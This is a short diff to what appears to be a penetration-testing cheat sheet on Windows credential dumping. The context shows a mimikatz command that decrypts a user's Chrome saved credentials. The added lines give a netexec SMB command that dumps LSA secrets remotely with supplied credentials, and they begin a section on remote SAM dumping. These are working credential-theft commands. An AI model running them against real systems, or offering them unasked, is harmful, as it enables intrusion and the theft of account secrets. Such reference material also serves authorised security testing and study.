@@ -108,5 +108,10 @@ mimikatz # dpapi::chrome /in:"C:\Users\bob\AppData\Local\Google\Chrome\User Data
 
 #### Dumping LSA secrets remotely
 ```bash
+netexec smb <TARGET IP> --local-auth -u <USERNAME> -p <PASSWORD> --lsa
+```
+
+#### Dumping SAM Remotely
+```bash
 netexec smb <TARGET IP> 
 ```
